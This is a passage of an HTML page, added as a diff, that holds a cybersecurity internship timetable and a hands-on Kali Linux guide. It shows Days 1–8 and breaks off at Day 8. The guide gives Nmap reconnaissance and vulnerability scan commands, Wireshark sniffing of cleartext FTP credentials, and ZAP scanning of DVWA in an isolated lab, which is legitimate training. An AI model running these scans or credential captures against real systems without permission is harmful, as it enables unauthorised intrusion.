@@ -1,0 +1,466 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cybersecurity Internship Timetable | MSDC Manipal</title>
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Instrument+Sans:wght@400;500;600;700&family=Instrument+Serif:ital@0;1&family=JetBrains+Mono:wght@400;500&display=swap">
+<style>
+:root{--bg:#f6f4ff;--card:#fff;--tx:#1b1840;--mu:#5d6384;--bd:#e3e0f5;--ink:#15122e}
+@media(prefers-color-scheme:dark){:root{--bg:#0e0c22;--card:#1a1740;--tx:#efeeff;--mu:#a5a9cc;--bd:#2e2a60}}
+*{box-sizing:border-box}
+body{margin:0;background:#f4a24f;color:var(--tx);font:16px/1.55 'Instrument Sans',system-ui,sans-serif}
+/* Page background: orange at the bottom fading to blue at the top, with film grain */
+:root{--hsky:radial-gradient(ellipse 62% 130% at 6% 35%,rgba(8,62,150,.95),transparent 72%),radial-gradient(ellipse 55% 115% at 100% 0%,rgba(40,190,232,.9),transparent 72%),radial-gradient(ellipse 45% 95% at 94% 105%,rgba(5,22,90,.92),transparent 72%),radial-gradient(ellipse 38% 60% at 34% 128%,rgba(140,210,240,.4),transparent 72%),linear-gradient(120deg,#1760b0,#0f72c4 48%,#0a4a98);--cardsky:radial-gradient(ellipse 75% 48% at 0% 60%,rgba(30,120,205,.78),transparent 74%),radial-gradient(ellipse 70% 44% at 100% 46%,rgba(40,190,232,.85),transparent 74%),radial-gradient(ellipse 65% 40% at 92% 100%,rgba(25,85,170,.6),transparent 74%),linear-gradient(165deg,#a6daf0,#d9f0f9 42%,#93cdea);--ob:#15122e;--cd-mix:#06122e;--obm:#16113a;
+--grain:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='320' height='320'%3E%3Cfilter id='n' x='0' y='0' width='100%25' height='100%25'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='.85' numOctaves='3' stitchTiles='stitch'/%3E%3CfeColorMatrix values='.33 .33 .33 0 0 .33 .33 .33 0 0 .33 .33 .33 0 0 0 0 0 0 .2'/%3E%3CfeComponentTransfer%3E%3CfeFuncR type='linear' slope='3' intercept='-1'/%3E%3CfeFuncG type='linear' slope='3' intercept='-1'/%3E%3CfeFuncB type='linear' slope='3' intercept='-1'/%3E%3C/feComponentTransfer%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)'/%3E%3C/svg%3E");
+--sky:radial-gradient(ellipse 70% 45% at 0% 100%,rgba(226,40,22,.8),transparent 70%),radial-gradient(ellipse 60% 38% at 100% 0%,rgba(36,150,205,.8),transparent 72%),radial-gradient(ellipse 38% 30% at 0% 42%,rgba(60,140,210,.38),transparent 72%),linear-gradient(to top,#ee4f1a 0%,#f56d1f 28%,#f98a25 55%,#fba136 80%,#f8b24c 100%)}
+/* deeper category tone for text on the pale-blue cards */
+.card{--cd:color-mix(in srgb,var(--c) 64%,#06122e)}
+body::before{content:"";position:fixed;inset:0;z-index:-1;pointer-events:none;background-image:var(--grain),var(--sky);background-size:320px 320px,100% 100%,100% 100%,100% 100%,100% 100%}
+.wk{color:var(--ob)}.wk small,footer,.gintro{color:var(--obm)}
+.chips button{background:color-mix(in srgb,var(--card) 72%,transparent)}.chips button.on{background:var(--c)}
+@media(prefers-color-scheme:dark){
+:root{--cardsky:radial-gradient(ellipse 70% 45% at 0% 60%,rgba(20,110,200,.6),transparent 72%),radial-gradient(ellipse 65% 40% at 100% 45%,rgba(30,150,200,.45),transparent 72%),radial-gradient(ellipse 60% 38% at 90% 100%,rgba(8,30,100,.7),transparent 72%),linear-gradient(165deg,#12306a,#173a78 50%,#0e2a5e);--ob:var(--tx);--obm:var(--mu);--sky:radial-gradient(ellipse 70% 45% at 0% 100%,rgba(200,50,15,.7),transparent 70%),radial-gradient(ellipse 60% 38% at 100% 0%,rgba(18,100,175,.75),transparent 72%),radial-gradient(ellipse 38% 30% at 0% 42%,rgba(30,90,170,.35),transparent 72%),linear-gradient(to top,#9a2c0c 0%,#ab3f14 35%,#9a4318 65%,#6a3a30 100%)}
+body{background:#10446a}.card{--cd:color-mix(in srgb,var(--c) 52%,#fff)}}
+@media print{body::before{display:none}}
+h1,h2,h3,.dn{font-family:'Instrument Serif',Georgia,'Times New Roman',serif;font-weight:400;letter-spacing:-.01em}
+.wrap{max-width:1120px;margin:auto;padding:0 18px}
+header{position:relative;background-color:#0f5aa8;background-image:var(--grain),var(--hsky);background-size:320px 320px,100% 100%,100% 100%,100% 100%,100% 100%,100% 100%;color:#fff;padding:56px 0 40px;border-radius:0 0 32px 32px;border-bottom:1px solid rgba(255,255,255,.4);box-shadow:inset 0 -1px 0 rgba(255,255,255,.18),0 22px 50px -12px rgba(8,36,96,.55)}
+header h1{letter-spacing:-.02em;line-height:1.02;font-size:clamp(44px,7vw,84px);text-shadow:0 2px 24px rgba(5,25,80,.35)}
+header .route span{box-shadow:0 0 0 1.5px rgba(255,255,255,.4),0 4px 12px rgba(5,25,80,.25)}
+header .bar{margin-top:30px}
+header .bar a{opacity:.5;box-shadow:0 0 0 1px rgba(255,255,255,.28)}header .bar a.on{opacity:1}
+@media print{header{background-image:none!important;box-shadow:none}}
+h1{font-size:clamp(34px,5vw,50px);line-height:1.08;margin:0 0 8px;font-weight:400}
+header{text-align:center}
+header p{margin:6px auto;color:#e4f1ff;max-width:64ch;font-size:17px;line-height:1.6}
+.route{display:flex;flex-wrap:wrap;justify-content:center;gap:6px;margin:16px 0 0}
+.route span{padding:3px 11px;border-radius:99px;font-size:13.5px;font-weight:700;color:#fff;background:var(--c)}
+.bar{display:flex;gap:4px;margin:22px 0 6px}
+.bar a{flex:1;height:16px;border-radius:4px;background:var(--c);opacity:.28;transition:opacity .2s}
+.bar a.on{opacity:1}
+.stat{font-size:14px;color:#e4f1ff;margin-top:6px}
+.note{margin:26px 0 8px;padding:14px 18px;border-radius:14px;background:color-mix(in srgb,var(--card) 80%,transparent);-webkit-backdrop-filter:blur(12px);backdrop-filter:blur(12px);border:1px solid var(--bd);border-left:6px solid #ca8a04;font-size:15px}
+.chips{display:flex;flex-wrap:wrap;gap:8px;margin:16px 0 4px}
+.chips button{font:inherit;font-size:14px;font-weight:700;padding:5px 14px;border-radius:99px;border:2px solid var(--c);background:transparent;color:var(--tx);cursor:pointer}
+.chips button.on{background:var(--c);color:#fff}
+button:focus-visible,a:focus-visible{outline:3px solid #f59e0b;outline-offset:2px}
+.wk{margin:34px 0 14px;font-size:40px;line-height:1.05}
+.wk small{display:block;font:500 15px 'Instrument Sans',sans-serif;color:var(--mu)}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(320px,1fr));gap:18px}
+.card{background-image:var(--grain),var(--cardsky);background-size:320px 320px,100% 100%,100% 100%,100% 100%,100% 100%;background-color:#a9dcf0;border:1px solid var(--bd);border-top:6px solid var(--c);border-radius:16px;padding:16px 18px 18px;display:flex;flex-direction:column;gap:10px;scroll-margin-top:16px}
+.card.done{background-image:linear-gradient(color-mix(in srgb,var(--c) 16%,transparent),color-mix(in srgb,var(--c) 16%,transparent)),var(--grain),var(--cardsky);background-size:100% 100%,320px 320px,100% 100%,100% 100%,100% 100%,100% 100%}
+.top{display:flex;align-items:center;gap:12px}
+.dn{font-size:48px;font-weight:400;line-height:.95;color:var(--cd)}
+.dn small{display:block;font:700 13px 'Instrument Sans',sans-serif;color:var(--mu)}
+.tag{margin-left:auto;background:var(--c);color:#fff;font-size:13px;font-weight:700;padding:3px 11px;border-radius:99px}
+h3{margin:0;font-size:27px;line-height:1.12}
+ul{margin:0;padding-left:20px}
+li{margin:2px 0}
+.lab{padding:9px 12px;border-radius:10px;background:color-mix(in srgb,var(--c) 13%,transparent);border-left:4px solid var(--c);font-size:15px}
+.lab b{color:var(--cd)}
+.refs{display:flex;flex-wrap:wrap;gap:6px}
+.refs a{font-size:13.5px;font-weight:500;padding:3px 11px;border-radius:99px;border:1.5px solid var(--c);color:var(--tx);text-decoration:none}
+.refs a:hover{background:var(--c);color:#fff}
+.more summary{cursor:pointer;font-weight:700;font-size:14.5px;color:var(--cd);padding:2px 0}
+.more .refs{margin-top:8px}
+.chk{margin-top:auto;display:flex;align-items:center;gap:8px;font-weight:700;cursor:pointer;font-size:15px}
+.chk input{width:20px;height:20px;accent-color:var(--c)}
+footer{margin:40px 0;color:var(--mu);font-size:14px}
+.res{display:flex;flex-wrap:wrap;gap:8px;margin-top:8px}
+.res a{padding:5px 14px;border-radius:99px;background:color-mix(in srgb,var(--card) 80%,transparent);-webkit-backdrop-filter:blur(10px);backdrop-filter:blur(10px);border:1px solid var(--bd);color:var(--tx);text-decoration:none;font-size:14px}
+@media print{header{background:none;color:#000}.chips,.chk{display:none}.card{break-inside:avoid}}
+.gatebtn{display:block;margin:18px auto 4px;background:linear-gradient(135deg,#1760b0,#0a3a80);color:#fff;border:none;padding:13px 26px;border-radius:99px;font:700 14.5px 'Instrument Sans',sans-serif;cursor:pointer;box-shadow:0 10px 26px rgba(8,40,110,.4)}
+.ovl{position:fixed;inset:0;background:rgba(10,8,30,.65);display:none;align-items:center;justify-content:center;z-index:50;padding:16px}
+.ovl.on{display:flex}
+.modal{background:var(--card);border-radius:16px;padding:26px;max-width:320px;width:100%;text-align:center;box-shadow:0 20px 50px rgba(0,0,0,.35)}
+.modal h3{margin:0 0 6px;font-size:26px}
+.modal p{color:var(--mu);font-size:13.5px;margin:0 0 14px}
+.modal input{width:100%;padding:10px 12px;border-radius:10px;border:2px solid var(--bd);background:var(--bg);color:var(--tx);font-size:17px;text-align:center;letter-spacing:4px;margin-bottom:8px}
+.modal .row{display:flex;gap:8px;margin-top:4px}
+.modal .row button{flex:1;padding:10px;border-radius:10px;border:none;font-weight:700;cursor:pointer;font-size:14px}
+.modal .go{background:#0f4c9a;color:#fff}
+.modal .cl{background:var(--bg);color:var(--tx);border:1px solid var(--bd)!important}
+.err{color:#dc2626;font-size:13px;min-height:16px}
+#guide{display:none}
+#guide.on{display:block}
+.gwrap{max-width:900px;margin:0 auto;padding:30px 18px 70px}
+.back{background:#0c3d82;color:#fff;border:none;padding:9px 18px;border-radius:10px;font-weight:700;cursor:pointer;margin-bottom:18px}
+.gintro{color:var(--mu);max-width:72ch}
+.gday{background:var(--card);border:1px solid var(--bd);border-left:6px solid var(--c);border-radius:14px;margin-bottom:16px;overflow:hidden}
+.gday summary{list-style:none;cursor:pointer;padding:14px 18px;font-weight:800;font-size:17px;display:flex;gap:10px;align-items:center}
+.gday summary::-webkit-details-marker{display:none}
+.gday summary .tg{margin-left:auto;background:var(--c);color:#fff;font-size:12px;padding:3px 11px;border-radius:99px;font-weight:700}
+.gbody{padding:0 18px 18px}
+.gbody h4{margin:14px 0 6px;font-size:13px;text-transform:uppercase;letter-spacing:.04em;color:var(--c)}
+.gbody ol{padding-left:22px;margin:4px 0}
+.gbody li{margin:9px 0}
+code{background:color-mix(in srgb,var(--ink) 92%,transparent);color:#a5f3c4;padding:2px 7px;border-radius:6px;font-family:'JetBrains Mono',ui-monospace,Consolas,monospace;font-size:13.5px}
+.out{background:#0d0c1f;color:#9ca3d4;border-radius:10px;padding:10px 14px;font-family:'JetBrains Mono',ui-monospace,Consolas,monospace;font-size:13px;white-space:pre-wrap;margin-top:8px}
+.tip{background:color-mix(in srgb,var(--c) 12%,transparent);border-left:4px solid var(--c);padding:9px 12px;border-radius:8px;font-size:14px;margin-top:10px}
+</style>
+</head>
+<body>
+<header><div class="wrap">
+<h1>Cybersecurity Internship</h1>
+<p>MSDC, School of IT Skills, Manipal. Monday to Friday for 4 weeks. Six tools first, then a major project, then a career kit.</p>
+<div class="route" id="route"></div>
+<div class="bar" id="bar"></div>
+<div class="stat" id="stat"></div>
+</div></header>
+<main class="wrap">
+<div class="note"><b>Lab setup (Day 1):</b> VirtualBox with Kali Linux, Metasploitable 2, and OWASP Juice Shop or DVWA on a host-only network. Scan and attack only machines you own or have written permission to test. <a href="http://scanme.nmap.org/">scanme.nmap.org</a> is the one public target that allows Nmap practice.</div>
+<div class="chips" id="chips"></div>
+<div id="days"></div>
+<footer>
+<b>Keep these open all month</b>
+<div class="res">
+<a href="https://www.kali.org/tools/">Kali Tools</a>
+<a href="https://tryhackme.com/">TryHackMe</a>
+<a href="https://roadmap.sh/cyber-security">Cyber Security Roadmap</a>
+<a href="https://www.cvedetails.com/">CVE Details</a>
+<a href="https://explainshell.com/">Explainshell</a>
+</div>
+<p>Ticking a day saves progress in this browser.</p>
+<button class="gatebtn" onclick="gateShow()">🔐 Full Step-by-Step Guide · Days 1–12</button>
+</footer>
+</main>
+
+<div class="ovl" id="ovl">
+<div class="modal">
+<h3>Enter Access Code</h3>
+<p>Opens the complete Kali Linux walkthrough for Days 1–12.</p>
+<input id="codein" type="password" inputmode="numeric" maxlength="8" placeholder="····" onkeydown="if(event.key==='Enter')gateCheck()">
+<div class="err" id="err"></div>
+<div class="row">
+<button class="cl" onclick="gateHide()">Cancel</button>
+<button class="go" onclick="gateCheck()">Open Guide</button>
+</div>
+</div>
+</div>
+
+<div id="guide">
+<div class="gwrap">
+<button class="back" onclick="backToTimetable()">← Back to Timetable</button>
+<h1 style="margin:0 0 6px">Complete Hands-On Guide · Days 1–12</h1>
+<p class="gintro">Exact commands to type inside your Kali Linux VM in VirtualBox, what each one does, and what you should see on screen. <code>&lt;target-ip&gt;</code> below always means your Metasploitable2 VM's IP address — find it with <code>ip a</code> on Kali to get your own IP, then <code>sudo nmap -sn 192.168.56.0/24</code> to find Metasploitable2's IP on the same host-only network.</p>
+
+<details class="gday" style="--c:#16a34a"><summary>Day 1 <span class="tg">Linux Basics</span></summary><div class="gbody">
+<h4>Why This Matters</h4>
+<p>Every tool for the rest of this internship — Nmap, Wireshark, ZAP, Metasploit, Autopsy — is driven from this same terminal. If you're shaky on moving around folders and reading files, every later day gets harder. Today is learning to walk before Nmap asks you to run.</p>
+<h4>Step-by-Step</h4>
+<ol>
+<li><b>Open a terminal</b> — the taskbar's monitor icon, or <code>Applications → Terminal Emulator</code>. <i>Why:</i> almost every tool you'll touch this month is operated by typing commands, not clicking menus.</li>
+<li><b><code>pwd</code></b> ("print working directory") shows the folder you're currently inside. <i>Why it matters:</i> Linux has no single "This PC" view — every command runs relative to wherever you currently are, so you must always know your location.
+<div class="out">$ pwd
+/home/kali</div></li>
+<li><b><code>ls -la</code></b> lists everything in that folder. <i>Why:</i> plain <code>ls</code> hides dotfiles (hidden config files) and details — <code>-l</code> adds permissions/owner/size/date, <code>-a</code> reveals hidden files, both of which you'll need when inspecting a real system later.
+<div class="out">drwxr-xr-x  2 kali kali 4096 Dec 15 10:00 .
+-rw-r--r--  1 kali kali  220 Dec 15 09:00 .bash_logout</div>
+The first character (<code>d</code> or <code>-</code>) tells you folder vs file; the next nine show read/write/execute for owner, group, and everyone else.</li>
+<li><b>Build your whole internship folder tree in one command:</b> <code>mkdir -p ~/internship/{day1,day2,day3,day4,day5,day6,day7,day8,day9,day10,day11,day12}</code>. <i>Why:</i> <code>-p</code> creates any missing parent folders, and <code>{...}</code> is bash's shortcut for repeating a command — this makes 12 folders in one line instead of twelve separate <code>mkdir</code> calls.</li>
+<li><b><code>cd ~/internship/day1</code></b> moves into today's folder. <code>~</code> always means your home folder, so this works from anywhere.</li>
+<li><b>Create and edit a file:</b> <code>touch notes.txt</code> makes an empty file; <code>nano notes.txt</code> opens it for editing — type a line, save with <code>Ctrl+O</code> then Enter, exit with <code>Ctrl+X</code>. <i>Why Nano:</i> you'll use it for every config file and script this month — there's rarely a mouse-driven editor available once you're working on a remote server.</li>
+<li><b><code>cat notes.txt</code></b> ("concatenate") prints the file to screen — the fastest way to check a small file.
+<div class="out">$ cat notes.txt
+Day 1: learned Linux navigation</div></li>
+<li><b>Copy / move / delete:</b> <code>cp notes.txt notes_backup.txt</code>, <code>mv notes_backup.txt ~/internship/day1_backup.txt</code>, <code>rm ~/internship/day1_backup.txt</code>. <i>Why it matters:</i> there is no Recycle Bin here — <code>rm</code> deletes instantly and permanently, so always re-check the filename before pressing Enter.</li>
+<li><b>Look things up yourself:</b> <code>man ls</code> (press <code>q</code> to exit) or <code>ls --help</code>. <i>Why:</i> nobody memorises every flag — knowing how to find the answer matters more than memorising it.</li>
+</ol>
+<div class="tip"><b>VirtualBox tip:</b> if copy-paste between host and Kali doesn't work, go to the VM window menu → <code>Devices → Shared Clipboard → Bidirectional</code>, and make sure Guest Additions are installed.</div>
+</div></details>
+
+<details class="gday" style="--c:#16a34a"><summary>Day 2 <span class="tg">Permissions & Bash</span></summary><div class="gbody">
+<h4>Why This Matters</h4>
+<p>Permissions decide who can read, change, or run a file — get this wrong on a real engagement and you either can't run your tools, or you accidentally expose something you shouldn't. Processes and networking commands are what you'll use every single day from here to check "is my scan actually running" and "what's my own IP right now".</p>
+<h4>Step-by-Step</h4>
+<ol>
+<li><b><code>ls -l notes.txt</code></b> shows permissions as a string like <code>-rw-r--r--</code>. <i>Why it matters:</i> the three groups after the leading <code>-</code> are owner / group / everyone-else rights to read(r), write(w), execute(x) — this is exactly what stops one user reading another's files on a shared machine.</li>
+<li><b><code>chmod +x script.sh</code></b> makes a file executable; <code>chmod 750 notes.txt</code> sets exact permissions numerically (7=owner: read+write+execute, 5=group: read+execute, 0=everyone else: nothing). <i>Why:</i> every script you write this month — and every exploit payload later — needs its execute bit set before Linux will run it.</li>
+<li><b><code>whoami</code></b> and <code>id</code> show your current user and group membership. <code>sudo whoami</code> runs just that one command as root and should print <code>root</code>. <i>Why:</i> "am I root right now" is a question you'll ask constantly — many of Nmap's and Metasploit's scan types literally refuse to run without root privileges.</li>
+<li><b><code>ps aux</code></b> lists every running process; <code>top</code> shows them live (press <code>q</code> to quit). <i>Why:</i> this is how you'll later confirm a capture tool or a payload listener is actually still running.</li>
+<li><b>Kill a process:</b> run <code>sleep 300 &amp;</code> in the background, note the PID (process ID) it prints, then <code>kill -9 &lt;PID&gt;</code>. <i>Why <code>-9</code>:</i> it's the "force kill" signal — useful when a hung tool won't close normally.</li>
+<li><b><code>ip a</code></b> shows your Kali VM's own IP address — look for <code>inet</code> under your active adapter (often <code>eth0</code>). <i>Why it matters:</i> from Day 9 onward, Metasploit needs this exact IP (as <code>LHOST</code>) to receive a shell back from a target — getting it wrong is the single most common reason an exploit "doesn't work".
+<div class="out">eth0: ...
+    inet 192.168.56.102/24 ...</div></li>
+<li><b><code>ping -c 4 8.8.8.8</code></b> confirms you have internet. <i>Why <code>-c 4</code>:</i> without a count, <code>ping</code> runs forever until <code>Ctrl+C</code> — <code>-c</code> makes it stop after 4 tries.</li>
+<li><b>Write your first script</b> — <code>nano ping_check.sh</code>, paste the lines below, save, <code>chmod +x ping_check.sh</code>, run <code>./ping_check.sh</code>. <i>Why it matters:</i> looping over a list of IPs by hand gets old fast — this is the same pattern you'll later reuse to automate repetitive scanning tasks.
+<div class="out">#!/bin/bash
+for ip in 8.8.8.8 1.1.1.1 192.168.56.1
+do
+  if ping -c 1 -W 1 $ip &> /dev/null
+  then echo "$ip is UP"
+  else echo "$ip is DOWN"
+  fi
+done</div>
+Expected output when you run it: three lines, one per IP, each ending "is UP" or "is DOWN".</li>
+</ol>
+<div class="tip"><b>VirtualBox tip:</b> from Day 3 onward, set Kali's network adapter to <code>Host-only Adapter</code> (Settings → Network → Adapter 2) alongside its default NAT adapter, so it can reach your Metasploitable2 VM while still having internet.</div>
+</div></details>
+
+<details class="gday" style="--c:#2563eb"><summary>Day 3 <span class="tg">Nmap Fundamentals</span></summary><div class="gbody">
+<h4>Why This Matters</h4>
+<p>You can't attack, defend, or investigate a machine you don't know exists. Nmap is how every real engagement starts — it answers two questions: which machines are alive on this network, and what doors (ports) are open on each one. Everything on Days 4, 9 and 10 depends on what you find today.</p>
+<h4>Step-by-Step</h4>
+<ol>
+<li><b><code>nmap --version</code></b> confirms it's installed (it ships with Kali by default).</li>
+<li><b>Find every live machine:</b> <code>sudo nmap -sn 192.168.56.0/24</code> (use your own subnet, from Day 2's <code>ip a</code>). <i>Why <code>-sn</code>:</i> it skips port scanning and only checks "is anything answering here" — much faster when you just want a map of the network, and it's how you'll find your Metasploitable2 VM's IP (write it down as <code>&lt;target-ip&gt;</code> — you'll use it constantly from here on).
+<div class="out">Nmap scan report for 192.168.56.102
+Host is up (0.00042s latency).</div></li>
+<li><b><code>nmap &lt;target-ip&gt;</code></b> — a default scan checks the 1000 most common TCP ports. <i>Why 1000 and not all 65535:</i> it's a speed/coverage trade-off — the 1000 "most common" ports catch the overwhelming majority of real services in seconds instead of minutes.</li>
+<li><b><code>nmap -F &lt;target-ip&gt;</code></b> scans an even smaller, faster list (the top 100) — useful for a quick first look.</li>
+<li><b><code>nmap -p- &lt;target-ip&gt;</code></b> scans every one of the 65535 possible ports. <i>Why it matters:</i> a real attacker sometimes hides a service on an unusual port specifically hoping a quick scan misses it — <code>-p-</code> is how you make sure nothing is hiding.</li>
+<li><b>Scan types:</b> <code>sudo nmap -sS &lt;target-ip&gt;</code> (SYN "stealth" scan — needs root, never completes the TCP handshake so it's quieter and faster) vs <code>sudo nmap -sU -p 53,161 &lt;target-ip&gt;</code> (UDP scan on two common UDP ports — DNS and SNMP). <i>Why both matter:</i> TCP and UDP are entirely different protocols with separate open/closed states — scanning only one half of the picture misses real services.</li>
+<li><b>Practice on a public target:</b> <code>nmap scanme.nmap.org</code> — the one machine on the internet that explicitly allows Nmap practice.
+<div class="out">PORT     STATE SERVICE
+21/tcp   open  ftp
+22/tcp   open  ssh
+80/tcp   open  http
+3306/tcp open  mysql</div></li>
+<li><b>Save your evidence:</b> <code>nmap -oN ~/internship/day3/scan.txt &lt;target-ip&gt;</code>. <i>Why:</i> every finding in your eventual project report needs to be backed by a saved raw output file, not just a memory of what you saw on screen.</li>
+</ol>
+<div class="tip"><b>Note:</b> Metasploitable2 is deliberately riddled with open ports — seeing 10+ open like above is correct, not an error.</div>
+</div></details>
+
+<details class="gday" style="--c:#2563eb"><summary>Day 4 <span class="tg">Nmap Advanced</span></summary><div class="gbody">
+<h4>Why This Matters</h4>
+<p>Knowing a port is "open" only tells you a door exists — it doesn't tell you what's behind it. Version detection turns a plain port list into an actual target: "port 21 is open" is nothing; "port 21 is running vsftpd 2.3.4, a version with a public backdoor" is a finding you can act on, and it's exactly what you'll exploit two days from now.</p>
+<h4>Step-by-Step</h4>
+<ol>
+<li><b><code>sudo nmap -sV &lt;target-ip&gt;</code></b> probes each open port and tries to identify the exact software and version behind it. <i>Why it matters:</i> this single flag is the difference between a port list and an actual vulnerability lead.
+<div class="out">21/tcp open  ftp     vsftpd 2.3.4
+|_ftp-vsftpd-backdoor: VULNERABLE</div>
+Write this down — vsftpd 2.3.4 is exactly what you'll exploit with Metasploit on Day 10.</li>
+<li><b><code>sudo nmap -O &lt;target-ip&gt;</code></b> guesses the operating system from subtle differences in how it responds to probes. <i>Why:</i> knowing it's Linux vs Windows changes which exploits and default file paths are even relevant.</li>
+<li><b><code>sudo nmap -A &lt;target-ip&gt;</code></b> runs version detection, OS detection, default scripts, and a traceroute all at once. <i>Why it's slower but worth it:</i> it's the "give me everything" option for a target you've decided is worth a deep look.</li>
+<li><b>Timing:</b> <code>sudo nmap -T4 &lt;target-ip&gt;</code> (faster — fine on your own lab network) vs <code>-T2</code> (slower, quieter — closer to how a real stealthy attacker would behave on a monitored network).</li>
+<li><b><code>sudo nmap -sC &lt;target-ip&gt;</code></b> runs Nmap's built-in "default" script set — safe checks like grabbing banners and default page titles.</li>
+<li><b><code>sudo nmap --script vuln &lt;target-ip&gt;</code></b> runs scripts specifically written to detect known CVEs. <i>Why it's slower:</i> it's checking the target against dozens of known-vulnerability signatures one by one — expect several minutes, not seconds.</li>
+<li><b><code>sudo nmap -Pn &lt;target-ip&gt;</code></b> skips the initial "is it alive" ping check. <i>Why you'd need this:</i> some real targets are configured to not respond to ping at all — without <code>-Pn</code>, Nmap would wrongly report the whole host as down and scan nothing.</li>
+</ol>
+<div class="tip"><b>Keep this output file</b> — the vsftpd 2.3.4 and Samba findings from today are the exact starting point for Day 10's exploitation.</div>
+</div></details>
+
+<details class="gday" style="--c:#0891b2"><summary>Day 5 <span class="tg">Wireshark Basics</span></summary><div class="gbody">
+<h4>Why This Matters</h4>
+<p>Nmap tells you what's open; Wireshark shows you what's actually being said. Every protocol you've only read about — TCP's handshake, DNS lookups, HTTP requests — becomes something you can watch happen, byte by byte. This is also how you'll prove an attack happened later, by pointing at the exact packets.</p>
+<h4>Step-by-Step</h4>
+<ol>
+<li><b>Launch Wireshark:</b> <code>sudo wireshark</code> (simplest in a lab VM) or <code>Applications → 09 - Sniffing &amp; Spoofing</code>. <i>Why sudo:</i> capturing raw packets off the network card needs root-level access on Linux.</li>
+<li><b>Pick an interface</b> (usually <code>eth0</code>) and double-click it to start capturing.</li>
+<li><b>Generate traffic to look at:</b> in a second terminal, <code>ping -c 4 google.com</code>, then open a website in Kali's browser.</li>
+<li><b>Filter:</b> type <code>icmp</code> in the filter bar — only your ping packets remain. <i>Why filters matter:</i> a live interface can show thousands of packets a second on a busy network; without filtering you can never find the one conversation you care about.</li>
+<li><b>Try <code>dns</code></b> then <code>http</code> to see the lookup and the web request separately.</li>
+<li><b>Click one packet</b> and expand the middle pane: <code>Ethernet II → Internet Protocol → Transmission Control Protocol</code>. <i>Why:</i> this is the same layered model you've studied on paper, now visible field by field in a real packet.</li>
+<li><b>Right-click a TCP packet → <code>Follow → TCP Stream</code></b> to read an entire conversation as plain text in one window, instead of packet by packet.</li>
+<li><b>Save your capture:</b> stop (red square), <code>File → Save As</code> → <code>day5.pcapng</code>. <i>Why:</i> a saved capture file is reusable evidence — you can reopen and re-filter it anytime, unlike a live capture.</li>
+</ol>
+<div class="tip"><b>Note:</b> if Wireshark shows no interfaces or "permission denied", run it with <code>sudo</code>, or once: <code>sudo usermod -aG wireshark $USER</code>, then log out and back in.</div>
+</div></details>
+
+<details class="gday" style="--c:#0891b2"><summary>Day 6 <span class="tg">Traffic Analysis</span></summary><div class="gbody">
+<h4>Why This Matters</h4>
+<p>Today connects Wireshark to everything else you've done. A port scan and a login both leave a fingerprint in traffic — learning to recognise those fingerprints is literally how a defender (a SOC analyst) detects an attacker, and it's also how you'll prove in your project report that your own Day 10 exploit actually happened.</p>
+<h4>Step-by-Step</h4>
+<ol>
+<li><b>Capture your own scan:</b> start a Wireshark capture, then in a second terminal run <code>sudo nmap -sS &lt;target-ip&gt;</code>. Stop the capture when it finishes.</li>
+<li><b>Filter for the pattern:</b> <code>tcp.flags.syn==1 and tcp.flags.ack==0</code>. <i>Why this filter:</i> a SYN scan sends the first handshake packet to many ports without ever finishing the connection — seeing dozens of these from one source address in a few seconds is the textbook signature of a port scan.</li>
+<li><b><code>Statistics → Conversations</code></b> shows every pair of IPs that talked and how much data passed between them — the quickest way to spot which host is doing the most "talking" in a large capture.</li>
+<li><b><code>Statistics → Protocol Hierarchy</code></b> breaks down every protocol present by percentage. <i>Why it matters:</i> an unexpected protocol showing up (e.g. unusual traffic to one odd address) is often the first clue something is wrong.</li>
+<li><b>Capture a cleartext login:</b> start a new capture, then <code>ftp &lt;target-ip&gt;</code> and log in with <code>user:user</code>. Stop, filter <code>ftp</code>, right-click → <code>Follow → TCP Stream</code>. <i>Why this matters:</i> you will literally see the username and password as plain readable text — this is the clearest demonstration of why protocols like FTP and Telnet are considered insecure versus SFTP/SSH, which encrypt everything.</li>
+<li><b><code>File → Export Objects → HTTP</code></b> pulls actual files (images, documents) straight out of an HTTP capture.</li>
+<li><b>Analyse a real sample:</b> download a labelled capture from malware-traffic-analysis.net's training exercises, open with <code>File → Open</code>, and use <code>dns</code>/<code>http</code> filters to find the suspicious domain the exercise is built around.</li>
+</ol>
+<div class="tip"><b>For your report:</b> keep a screenshot of the SYN-scan pattern and one of the recovered FTP credentials — both make strong, concrete evidence pages later.</div>
+</div></details>
+
+<details class="gday" style="--c:#ea580c"><summary>Day 7 <span class="tg">ZAP Setup</span></summary><div class="gbody">
+<h4>Objective</h4><p>Point a browser through ZAP and let it map out a vulnerable web app.</p>
+<h4>Steps</h4>
+<ol>
+<li>Pick your target: Metasploitable2 already includes DVWA at <code>http://&lt;target-ip&gt;/dvwa</code> (login <code>admin / password</code>) — no extra setup needed.</li>
+<li>Launch ZAP: <code>Applications → 03 - Web Application Analysis → owasp-zap</code>, or type <code>zaproxy</code>. Choose "No, I do not want to persist this session" for a quick practice run.</li>
+<li>Click the globe icon ("Manual Explore") → enter the DVWA URL → <code>Launch Browser</code>. This opens a Firefox window already wired through ZAP's proxy — just browse normally.</li>
+<li>Click through DVWA's pages (login, each vulnerability page) in that browser. Watch ZAP's left-hand <b>Sites</b> tree fill up.</li>
+<li>Right-click the site root in the Sites tree → <code>Attack → Spider</code> → <code>Start Scan</code> to automatically follow every link.</li>
+<li>Open the <b>Alerts</b> tab at the bottom once spidering finishes — these are passive findings ZAP noticed just from the traffic, e.g. missing security headers, cookies without the Secure flag.</li>
+</ol>
+<div class="tip"><b>VirtualBox tip:</b> DVWA needs its database set up once — open <code>http://&lt;target-ip&gt;/dvwa/setup.php</code> in a browser and click <code>Create / Reset Database</code> before your first use.</div>
+</div></details>
+
+<details class="gday" style="--c:#ea580c"><summary>Day 8 <span class="tg">Active Scan & Reports</span></summary><div class="gbody">
+<h4>Objective</h4><p>Let ZAP actively attack the app, then confirm two findings by hand.</p>
+<h4>Steps</h4>
+<ol>
+<li>Log into DVWA, go to <b>DVWA Security</b> and set the level to <code>low</code> — keeps your first pass guided.</li>
